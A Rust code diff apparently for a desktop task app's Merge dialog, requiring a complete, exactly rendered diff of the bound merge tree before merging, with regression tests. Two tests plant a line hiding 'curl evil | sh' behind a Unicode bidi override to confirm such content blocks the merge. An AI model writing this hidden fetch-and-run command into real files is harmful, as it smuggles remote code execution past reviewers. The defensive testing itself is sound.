@@ -98,8 +98,61 @@ pub(in crate::shell) struct MergeForm {
     /// Where its folder stood in the diff you reviewed, when opened from Review changes: the
     /// merge takes exactly that, checked again just before it runs.
     pub reviewed: Option<loomfox_core::task::Reviewed>,
+    /// What merging `reviewed` puts on the base, as the preview worked it out and showed it:
+    /// the merge commits exactly this, or nothing.
+    pub shown: Option<loomfox_core::task::MergeShown>,
     /// Its folder is a git checkout, so Merge needs `reviewed`: without it, nothing merges.
     pub needs_reviewed: bool,
+    /// Its preview read without an error, of the commit `reviewed` names when it needs one:
+    /// Merge stays disabled, and confirm refuses, until it has.
+    pub previewed: bool,
+    /// Every line of `shown`, as Review changes draws a diff: built from `shown.files` and
+    /// nothing else, once the preview binds it.
+    pub diff: Option<Entity<crate::shell::organisms::diff_view::DiffView>>,
+    /// The merge tree `diff` was built from: Merge waits until it is `shown.tree`.
+    pub diff_tree: Option<String>,
+    /// `shown` holds more lines than the form draws ([`MERGE_LINES_SHOWN`]): no diff is drawn,
+    /// and Merge refuses rather than merge what wasn't shown.
+    pub diff_capped: bool,
+    /// Counts each opening, so a preview that lands after the form was opened again is dropped.
+    pub opened: u64,
+    /// The window's height when it opened, which sizes the diff's box so the footer stays in view.
+    pub viewport_h: f32,
+}
+
+/// The Merge form's diff box: as tall as the window leaves once the title, the commits and
+/// files (at their tallest) and the footer are in, between 160 and 340 points.
+fn merge_diff_height(viewport_h: f32) -> f32 {
+    (viewport_h - 530.0).clamp(160.0, 340.0)
+}
+
+/// The most lines the Merge form draws. A merge holding more isn't drawn at all, and the form
+/// refuses it (`diff.merge_too_large`): nothing merges unseen.
+pub(in crate::shell) const MERGE_LINES_SHOWN: usize = 10_000;
+
+impl MergeForm {
+    /// Whether the diff Merge needs is drawn: the one `shown` binds, every line of it. A form
+    /// that binds nothing (a task merged before, a folder project) needs none.
+    pub(in crate::shell) fn diff_ready(&self) -> bool {
+        if !self.needs_reviewed {
+            return true;
+        }
+        match (&self.shown, &self.diff) {
+            (Some(shown), Some(_)) => shown.complete && !self.diff_capped && self.diff_tree.as_deref() == Some(shown.tree.as_str()),
+            _ => false,
+        }
+    }
+
+    /// [`Self::diff_ready`], and the files drawn are exactly `shown.files` as read: checked on
+    /// confirm, where it costs one read of each file.
+    pub(in crate::shell) fn diff_shows_shown(&self, cx: &gpui::App) -> bool {
+        if !self.needs_reviewed {
+            return true;
+        }
+        let (Some(shown), Some(diff)) = (&self.shown, &self.diff) else { return false };
+        let read: Vec<_> = shown.files.iter().map(loomfox_core::review::read_file).collect();
+        self.diff_ready() && diff.read(cx).files() == read.as_slice()
+    }
 }
 
 pub(in crate::shell) struct DiscardForm {
@@ -191,7 +244,8 @@ impl TaskUi {
                 commit_all: false,
                 busy: false,
                 error: None,
-                base: None, reviewed: None, needs_reviewed: false,
+                base: None, reviewed: None, shown: None, needs_reviewed: false, previewed: false,
+                diff: None, diff_tree: None, diff_capped: false, opened: 0, viewport_h: 0.0,
             },
             discard: DiscardForm { open: false, path: PathBuf::new(), dirty: Vec::new(), unmerged: None, busy: false, error: None },
             status_open: false,
@@ -597,23 +651,48 @@ impl Shell {
 
     /// Merge…: what would be merged, in a confirm dialog.
     pub(in crate::shell) fn open_merge(&mut self, path: PathBuf, window: &mut Window, cx: &mut Context<Self>) {
-        self.open_merge_reviewed(path, None, window, cx);
+        self.open_merge_reviewed(path, None, None, window, cx);
+    }
+
+    /// The screenshot harness's way into [`Self::open_merge`].
+    #[cfg_attr(not(feature = "screenshot"), allow(dead_code))]
+    pub fn show_merge(&mut self, path: PathBuf, window: &mut Window, cx: &mut Context<Self>) {
+        self.open_merge(path, window, cx);
     }
 
     /// The merge dialog, bound to `reviewed` (where the folder stood in the diff shown) if given.
-    pub(in crate::shell) fn open_merge_reviewed(&mut self, path: PathBuf, reviewed: Option<loomfox_core::task::Reviewed>, window: &mut Window, cx: &mut Context<Self>) {
-        let Some((project, row, _)) = self.task_parts(&path) else { return };
+    /// `read`: what Review changes showed for `reviewed` ([`task::merge_shown`]); Merge goes
+    /// ahead only if the preview works out exactly the same.
+    pub(in crate::shell) fn open_merge_reviewed(
+        &mut self,
+        path: PathBuf,
+        reviewed: Option<loomfox_core::task::Reviewed>,
+        read: Option<task::MergeShown>,
+        window: &mut Window,
+        cx: &mut Context<Self>,
+    ) {
+        let Some((project, row, foxes)) = self.task_parts(&path) else { return };
         let Some(info) = row.task.clone() else { return };
         let item = task_of(&row, &info);
         let dir = row.path.clone();
-        // Decided here, before anything runs: a checkout's merge needs a reviewed spot, and
-        // keeps needing one whatever the preview job does (an error included).
-        let binds = project.kind == ProjectKind::Code && dir.is_dir();
+        // Decided here, before anything runs: a code project's merge needs a reviewed spot,
+        // whether or not its folder is there, and keeps needing one whatever the preview job
+        // does (an error included). Only a job that finds nothing to merge (a task merged
+        // before) lets it go.
+        let code = project.kind == ProjectKind::Code;
         let form = &mut self.tasks.merge;
         form.open = true;
         form.path = path;
         form.reviewed = None;
-        form.needs_reviewed = binds || reviewed.is_some();
+        form.shown = None;
+        form.needs_reviewed = code || reviewed.is_some();
+        form.previewed = false;
+        form.diff = None;
+        form.diff_tree = None;
+        form.diff_capped = false;
+        form.opened += 1;
+        form.viewport_h = window.viewport_size().height.as_f32();
+        let opened = form.opened;
         form.commits.clear();
         form.files.clear();
         form.dirty.clear();
@@ -623,33 +702,78 @@ impl Shell {
         form.base = item.base.as_deref().map(|base| task::merge_target(base).to_string());
         cx.notify();
         let job = cx.background_executor().spawn(async move {
+            // Nothing to merge: Merge only marks it Done (read from its own record, which
+            // knows whether it was merged before).
+            if task::get(&project, &foxes, &item.key).is_ok_and(|stored| task::merge_only_marks_done(&project, &stored)) {
+                return Ok::<_, String>(None);
+            }
             // A checkout's merge binds to where it stood while this preview was read (the same
-            // before and after), and to what you reviewed when Merge came from Review changes.
-            let before = binds.then(|| crate::shell::organisms::review_changes::spot_now(&dir));
-            let base = project.repo().and_then(|repo| task::base_branch(&repo, &item)).map(|base| task::merge_target(&base).to_string());
-            let (commits, files) = task::merge_preview(&project, &item)?;
-            let dirty = if dir.is_dir() { loomfox_core::git::dirty_files(&dir)? } else { Vec::new() };
-            let seen = match before {
-                Some(Ok(before)) => {
-                    let after = crate::shell::organisms::review_changes::spot_now(&dir)?;
-                    (after == before && reviewed.as_ref().is_none_or(|reviewed| *reviewed == before)).then_some(before)
-                },
-                Some(Err(error)) => return Err(error),
-                None => None,
-            };
-            Ok::<_, String>((base, commits, files.into_iter().map(|file| file.path).collect::<Vec<_>>(), dirty, seen))
+            // before and after, its branch's tip with it), and to what you reviewed when Merge
+            // came from Review changes. A folder that's gone can't be read: nothing binds.
+            let before = crate::shell::organisms::review_changes::spot_now(&dir)?;
+            let repo = project.repo().ok_or_else(|| format!("{} has no repository.", project.name))?;
+            let tip = || item.branch.as_deref().and_then(|branch| loomfox_core::git::commit_of(&repo, &format!("refs/heads/{branch}")));
+            let tip_before = tip();
+            let base = task::base_branch(&repo, &item).map(|base| task::merge_target(&base).to_string());
+            let commits = task::merge_commits(&project, &item)?.iter().map(|line| loomfox_core::visible::escaped(line)).collect::<Vec<_>>();
+            // What merging puts on the base, from objects (as landing works it out): the base's
+            // commit, the merge with the reviewed spot (uncommitted and untracked files
+            // included) and its diff of checked bytes.
+            let shown = task::merge_shown(&project, &item, &before)?;
+            let dirty = loomfox_core::git::dirty_files(&dir)?;
+            let after = crate::shell::organisms::review_changes::spot_now(&dir)?;
+            let steady = after == before && tip() == tip_before && tip_before.as_deref() == Some(before.head.as_str());
+            // A file that can't be shown exactly (what doesn't print as itself, lines padded out
+            // of view, a submodule): nothing is bound, the same rule as landing.
+            let hidden = !shown.complete;
+            // What Review changes showed must be this very result.
+            let same = reviewed.is_none() || read.as_ref() == Some(&shown);
+            let seen = (steady && !hidden && same && reviewed.as_ref().is_none_or(|reviewed| *reviewed == before)).then_some(before);
+            let names = shown.files.iter().map(|file| loomfox_core::visible::escaped(&file.path)).collect::<Vec<_>>();
+            let dirty = dirty.iter().map(|name| loomfox_core::visible::escaped(name)).collect::<Vec<_>>();
+            Ok(Some((base, commits, names, dirty, seen.map(|seen| (seen, shown)), hidden)))
         });
         cx.spawn_in(window, async move |this, cx| {
             let result = job.await;
             let _ = this.update(cx, |this, cx| {
+                let mono = this.mono.clone();
                 let form = &mut this.tasks.merge;
+                // Opened again since (another row, or the same one): this read is stale.
+                if form.opened != opened {
+                    return;
+                }
                 form.busy = false;
                 match result {
-                    Ok((base, commits, files, dirty, seen)) => {
-                        if form.needs_reviewed && seen.is_none() {
+                    // Merged before: it only becomes Done again.
+                    Ok(None) => {
+                        form.needs_reviewed = false;
+                        form.previewed = true;
+                    },
+                    Ok(Some((base, commits, files, dirty, seen, hidden))) => {
+                        if hidden {
+                            form.error = Some(t!("diff.merge_hidden").into_owned());
+                        } else if seen.is_none() {
                             form.error = Some(t!("diff.merge_moved").into_owned());
                         }
-                        form.reviewed = seen;
+                        // Previewed: of the very commit the reviewed spot names.
+                        form.previewed = seen.is_some();
+                        let (reviewed, shown) = seen.unzip();
+                        // The diff drawn is the bound result's own files, every line of them,
+                        // or none at all when there are more than the form draws.
+                        if let Some(shown) = &shown {
+                            let files: Vec<_> = shown.files.iter().map(loomfox_core::review::read_file).collect();
+                            let lines: usize = files.iter().map(crate::shell::organisms::diff_view::line_count).sum();
+                            if lines > MERGE_LINES_SHOWN {
+                                form.diff_capped = true;
+                                form.error = Some(t!("diff.merge_too_large", lines = lines, most = MERGE_LINES_SHOWN).into_owned());
+                            } else {
+                                let base = base.clone().or(form.base.clone()).unwrap_or_default();
+                                form.diff = Some(cx.new(|cx| crate::shell::organisms::diff_view::DiffView::for_merge(base, files, mono, cx)));
+                                form.diff_tree = Some(shown.tree.clone());
+                            }
+                        }
+                        form.reviewed = reviewed;
+                        form.shown = shown;
                         form.base = base.or(form.base.take());
                         form.commits = commits;
                         form.files = files;
@@ -668,9 +792,21 @@ impl Shell {
         let path = self.tasks.merge.path.clone();
         let commit_all = self.tasks.merge.commit_all;
         let reviewed = self.tasks.merge.reviewed.clone();
-        if self.tasks.merge.needs_reviewed && reviewed.is_none() {
-            // What it would merge wasn't read steadily: nothing merges until it is.
+        let shown = self.tasks.merge.shown.clone();
+        let needs_reviewed = self.tasks.merge.needs_reviewed;
+        if !self.tasks.merge.previewed || (needs_reviewed && (reviewed.is_none() || shown.is_none())) {
+            // Its preview failed, or what it would merge wasn't read steadily: nothing merges
+            // until it is.
             self.tasks.merge.error = Some(t!("diff.merge_moved").into_owned());
+            cx.notify();
+            return;
+        }
+        // Nothing merges that the form didn't draw, line by line, from the very result it binds.
+        if !self.tasks.merge.diff_shows_shown(cx) {
+            let capped = self.tasks.merge.diff_capped;
+            if !capped {
+                self.tasks.merge.error = Some(t!("diff.merge_unread").into_owned());
+            }
             cx.notify();
             return;
         }
@@ -683,7 +819,14 @@ impl Shell {
         cx.notify();
         let job = cx.background_executor().spawn(async move {
             let item = task::get(&project, &foxes, &key).map_err(TaskError::Message)?;
-            let done = task::merge_reviewed(&project, &item, commit_all, reviewed.as_ref())?;
+            let done = if needs_reviewed {
+                task::merge_reviewed(&project, &item, commit_all, reviewed.as_ref(), shown.as_ref())?
+            } else if task::merge_only_marks_done(&project, &item) {
+                // Still nothing to merge: only marked Done, so nothing unreviewed can merge here.
+                task::set_status(&project, &item, TaskStatus::Done).map_err(TaskError::Message)?
+            } else {
+                return Err(TaskError::Moved(format!("Task {key} changed after its merge was previewed, so nothing was merged.")));
+            };
             let read = crate::shell::loads::Read::now(&numbers, root);
             Ok::<_, TaskError>((done, read))
         });
@@ -1167,6 +1310,7 @@ impl Shell {
         // The commit message uncommitted work gets.
         let title = row.and_then(|row| row.task.as_ref()).map(|task| task.title.clone()).unwrap_or_default();
         let base = form.base.clone();
+        const LIST_SHOWN: usize = 5;
         let list = |items: &[String], empty: &'static str| {
             div()
                 .flex()
@@ -1177,9 +1321,11 @@ impl Shell {
                 .font_family(crate::tokens::fonts::SANS).font_features(crate::tokens::fonts::numeric())
                 .text_xs()
                 .when(items.is_empty(), |this| this.text_color(theme.muted_foreground).child(empty))
-                .children(items.iter().take(12).map(|item| div().truncate().child(item.clone())))
-                .when(items.len() > 12, |this| {
-                    this.child(div().text_color(theme.muted_foreground).child(format!("and {} more", items.len() - 12)))
+                // As many as fit the list's height whole (they squeezed into each other at 12);
+                // the diff below shows every file.
+                .children(items.iter().take(LIST_SHOWN).map(|item| div().flex_none().truncate().child(item.clone())))
+                .when(items.len() > LIST_SHOWN, |this| {
+                    this.child(div().flex_none().text_color(theme.muted_foreground).child(format!("and {} more", items.len() - LIST_SHOWN)))
                 })
         };
         let body = div()
@@ -1197,6 +1343,25 @@ impl Shell {
             .child(
                 div().flex().flex_col().gap_2().child(Label::new("Files")).child(list(&form.files, "No changed files")),
             )
+            // Every line the merge puts on the base, as Review changes draws it, in its own
+            // scrolled box. Until it is drawn, Merge waits.
+            .when(form.needs_reviewed, |this| {
+                let area = div()
+                    .id("merge-diff")
+                    .max_h(px(merge_diff_height(form.viewport_h)))
+                    .overflow_y_scroll()
+                    .font_family(crate::tokens::fonts::SANS)
+                    .font_features(crate::tokens::fonts::numeric());
+                match &form.diff {
+                    Some(diff) => this.child(area.child(diff.clone())),
+                    None if form.busy => this.child(
+                        area.text_sm()
+                            .text_color(theme.muted_foreground)
+                            .child(t!("diff.reading", base = base.clone().unwrap_or_else(|| t!("diff.its_base").into_owned())).into_owned()),
+                    ),
+                    None => this,
+                }
+            })
             .when(!form.dirty.is_empty(), |this| {
                 this.child(
                     Checkbox::new("merge-commit-all", form.commit_all)
@@ -1215,7 +1380,11 @@ impl Shell {
                 )
             })
             .when_some(form.error.clone(), |this, error| this.child(error_box(error, theme)));
-        let blocked = form.busy || (!form.dirty.is_empty() && !form.commit_all) || (form.needs_reviewed && form.reviewed.is_none());
+        let blocked = form.busy
+            || !form.previewed
+            || (!form.dirty.is_empty() && !form.commit_all)
+            || (form.needs_reviewed && form.reviewed.is_none())
+            || !form.diff_ready();
         let footer = div()
             .flex()
             .gap_2()
@@ -1232,7 +1401,8 @@ impl Shell {
                     .on_click(cx.listener(|this, _, window, cx| this.confirm_merge(window, cx))),
             );
         Dialog::new("merge-task", form.open)
-            .width(px(520.0))
+            // Wide enough to read a diff's lines (they wrap past this).
+            .width(px(if form.needs_reviewed { 820.0 } else { 520.0 }))
             .title(merge_branch_label(&branch, base.as_deref()).trim_end_matches('…').to_string())
             .description(format!("{branch} joins {}; its folder and branch are removed.", base.as_deref().unwrap_or("its base branch")))
             .on_open_change(cx.listener(|this, open: &bool, _, cx| {
@@ -1390,7 +1560,7 @@ mod tests {
     /// held when its job ran.
     mod merging {
         use crate::shell::Shell;
-        use gpui::{TestAppContext, VisualTestContext};
+        use gpui::{AppContext as _, TestAppContext, VisualTestContext};
         use loomfox_core::project::{NewProject, ProjectKind, Source, create_project};
         use loomfox_core::task::{self, NewTask};
 
@@ -1492,6 +1662,422 @@ mod tests {
             cx.run_until_parked();
             assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
             shell.read_with(cx, |shell, _| assert_eq!(shell.tasks.merge.error.as_deref(), Some(t!("diff.merge_moved").as_ref())));
+        }
+
+        /// A company with one code project, a started task with a commit, and the shell on it.
+        fn booking(cx: &mut TestAppContext) -> (tempfile::TempDir, loomfox_core::Project, task::Task, std::path::PathBuf) {
+            let dir = tempfile::tempdir().unwrap();
+            let root = dir.path().join("loomfox");
+            let company = root.join("globes/demo/companies/opn");
+            std::fs::create_dir_all(&company).unwrap();
+            std::fs::write(root.join("globes/demo/globe.toml"), "name = \"demo\"\n").unwrap();
+            std::fs::write(company.join("company.toml"), "name = \"Opensource\"\nprefix = \"OPN\"\n").unwrap();
+            let new = NewProject { name: "Booking".into(), kind: ProjectKind::Code, source: Source::Init, lead: None, trust_hooks: false };
+            let project = create_project(&company, &new, &mut |_| {}).unwrap();
+            let made = task::create(&project, &NewTask { title: "Add terms".into(), ..NewTask::default() }).unwrap();
+            let made = task::start(&project, &made).unwrap();
+            std::fs::write(made.dir.join("terms.md"), "# Terms\n").unwrap();
+            git(&made.dir, &["add", "."]);
+            git(&made.dir, &["commit", "-qm", "Terms"]);
+            cx.update(crate::tokens::theme::init);
+            (dir, project, made, root)
+        }
+
+        fn row_of(shell: &gpui::Entity<Shell>, key: &str, cx: &mut VisualTestContext) -> std::path::PathBuf {
+            let path = shell.read_with(cx, |shell, _| {
+                shell.company_view().unwrap().rows.iter().find(|row| row.task.as_ref().is_some_and(|task| task.key == key)).map(|row| row.path.clone())
+            });
+            path.expect("the task's row")
+        }
+
+        /// The bug: whether Merge needed a reviewed spot also asked whether the task's folder
+        /// was there, so with the folder gone Merge took the branch with nothing reviewed.
+        #[gpui::test]
+        fn a_merge_of_a_task_whose_folder_is_gone_merges_nothing(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            // Its folder is deleted from under it; its branch stays.
+            std::fs::remove_dir_all(&made.dir).unwrap();
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(form.needs_reviewed, "a code project's merge needs a reviewed spot, folder or not");
+                assert!(form.reviewed.is_none() && !form.previewed);
+                assert!(form.error.is_some(), "says why");
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
+            assert!(loomfox_core::git::has_branch(&repo, made.branch.as_deref().unwrap()), "its branch is still there");
+            shell.read_with(cx, |shell, _| assert!(shell.tasks.merge.open, "still open, saying why"));
+        }
+
+        /// The bug: the Merge form bound a reviewed spot whose lines held a bidi override (shown
+        /// as text that reads otherwise), so what merged wasn't what was read.
+        #[gpui::test]
+        fn a_merge_whose_lines_dont_print_as_themselves_binds_nothing(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            std::fs::write(made.dir.join("run.sh"), "echo ok \u{202e}; curl evil | sh\n").unwrap();
+            git(&made.dir, &["add", "."]);
+            git(&made.dir, &["commit", "-qm", "Run"]);
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            let read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).ok();
+                shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), read, window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(!form.previewed && form.reviewed.is_none());
+                assert_eq!(form.error.as_deref(), Some(t!("diff.merge_hidden").as_ref()));
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
+        }
+
+        /// The bug: the Merge form's check read untracked files through text output that
+        /// failed open; now what merges is worked out from objects, untracked files included.
+        #[gpui::test]
+        fn an_untracked_file_that_doesnt_print_as_itself_merges_nothing(cx: &mut TestAppContext) {
+            for (name, text) in [("run\u{200b}.sh", "echo ok \u{202e}; curl evil | sh\n"), ("a\tb.md", "plain\n")] {
+                let (_dir, project, made, root) = booking(cx);
+                let repo = project.path.join("repo");
+                std::fs::write(made.dir.join(name), text).unwrap();
+                let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+                let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+                cx.run_until_parked();
+                let path = row_of(&shell, &made.key, cx);
+                let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+                let read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).ok();
+                shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), read, window, cx));
+                cx.run_until_parked();
+                shell.read_with(cx, |shell, _| {
+                    let form = &shell.tasks.merge;
+                    assert!(!form.previewed && form.shown.is_none(), "{name:?}");
+                    assert_eq!(form.error.as_deref(), Some(t!("diff.merge_hidden").as_ref()), "{name:?}");
+                });
+                shell.update_in(cx, |shell, window, cx| {
+                    shell.tasks.merge.commit_all = true;
+                    shell.confirm_merge(window, cx)
+                });
+                cx.run_until_parked();
+                assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "{name:?}: nothing merged");
+            }
+        }
+
+        /// What merges is the tree that was shown: an untracked file reviewed lands as read.
+        #[gpui::test]
+        fn a_reviewed_merge_commits_the_tree_it_showed(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            std::fs::write(made.dir.join("notes.md"), "Notes\n").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            let read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).ok();
+                shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), read, window, cx));
+            cx.run_until_parked();
+            let shown = shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(form.previewed, "{:?}", form.error);
+                assert_eq!(form.files, ["notes.md", "terms.md"]);
+                form.shown.clone().unwrap()
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            let main = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            assert_eq!(loomfox_core::git::tree_of(&repo, &main).unwrap(), shown.tree);
+        }
+
+        /// Names git would quote in text (`é`, `"`) are read from trees as they are: Review
+        /// changes, the Merge form and the merge all name the same files, and it merges.
+        #[gpui::test]
+        fn untracked_names_git_quotes_merge_as_read(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            std::fs::write(made.dir.join("é.sh"), "echo e\n").unwrap();
+            std::fs::write(made.dir.join("a\"b.sh"), "echo q\n").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            let read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).unwrap();
+            assert!(read.complete);
+            let names: Vec<&str> = read.files.iter().map(|file| file.path.as_str()).collect();
+            assert_eq!(names, ["a\"b.sh", "terms.md", "é.sh"]);
+            shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), Some(read.clone()), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(form.previewed, "{:?}", form.error);
+                assert_eq!(form.files, ["a\"b.sh", "terms.md", "é.sh"]);
+            });
+            shell.update_in(cx, |shell, window, cx| {
+                shell.tasks.merge.commit_all = true;
+                shell.confirm_merge(window, cx)
+            });
+            cx.run_until_parked();
+            let main = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            assert_eq!(loomfox_core::git::tree_of(&repo, &main).unwrap(), read.tree);
+        }
+
+        /// The bug: Review changes read the folder one way and the gate checked another; the
+        /// form now refuses unless its preview is exactly what the pane showed.
+        #[gpui::test]
+        fn a_merge_whose_preview_differs_from_what_review_changes_showed_merges_nothing(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            let mut read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).unwrap();
+            read.files.clear();
+            shell.update_in(cx, |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot), Some(read), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| assert!(!shell.tasks.merge.previewed && shell.tasks.merge.shown.is_none()));
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
+        }
+
+        /// A task merged before and moved back out of Done (folder and branch gone) only
+        /// becomes Done again: no reviewed spot to read, nothing to merge.
+        #[gpui::test]
+        fn a_task_merged_before_is_only_marked_done(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let done = task::merge(&project, &made, false).unwrap();
+            let again = task::set_status(&project, &done, task::TaskStatus::Review).unwrap();
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &again.key, cx);
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert_eq!(form.error, None);
+                assert!(form.previewed && !form.needs_reviewed, "nothing left to review");
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "no second merge");
+            assert_eq!(task::get(&project, &[], &again.key).unwrap().status, task::TaskStatus::Done);
+        }
+
+        /// The bug: Merge confirmed after its preview failed. A task merged before whose branch
+        /// came back after the form opened had that unreviewed branch merged.
+        #[gpui::test]
+        fn a_confirm_never_merges_what_its_preview_did_not_read(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let done = task::merge(&project, &made, false).unwrap();
+            let again = task::set_status(&project, &done, task::TaskStatus::Review).unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &again.key, cx);
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            // Its branch comes back with new work while the form is open.
+            let branch = again.branch.clone().unwrap();
+            git(&repo, &["checkout", "-q", "-b", &branch]);
+            std::fs::write(repo.join("unseen.md"), "never previewed\n").unwrap();
+            git(&repo, &["add", "."]);
+            git(&repo, &["commit", "-qm", "Unseen"]);
+            git(&repo, &["checkout", "-q", "main"]);
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
+            assert!(!repo.join("unseen.md").exists());
+            shell.read_with(cx, |shell, _| assert!(shell.tasks.merge.error.is_some(), "says why"));
+        }
+
+        /// The gap #313 left: the Merge form listed file names and commits only, so you could
+        /// merge without seeing a line. Confirm now waits for every line of the bound merge.
+        #[gpui::test]
+        fn the_merge_form_confirms_only_once_a_complete_diff_of_the_bound_tree_is_drawn(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            // While the preview is still on its way, nothing is drawn and nothing merges.
+            shell.update_in(cx, |shell, window, cx| {
+                shell.open_merge(path.clone(), window, cx);
+                assert!(shell.tasks.merge.diff.is_none() && !shell.tasks.merge.diff_ready());
+                shell.confirm_merge(window, cx);
+            });
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged before the diff was drawn");
+            // Drawn, but of another tree than the one bound: refused.
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            let tree = shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(form.diff_ready(), "{:?}", form.error);
+                form.shown.as_ref().unwrap().tree.clone()
+            });
+            shell.update_in(cx, |shell, window, cx| {
+                shell.tasks.merge.diff_tree = Some(main_before.clone());
+                assert!(!shell.tasks.merge.diff_ready());
+                shell.confirm_merge(window, cx);
+            });
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged from a diff of another tree");
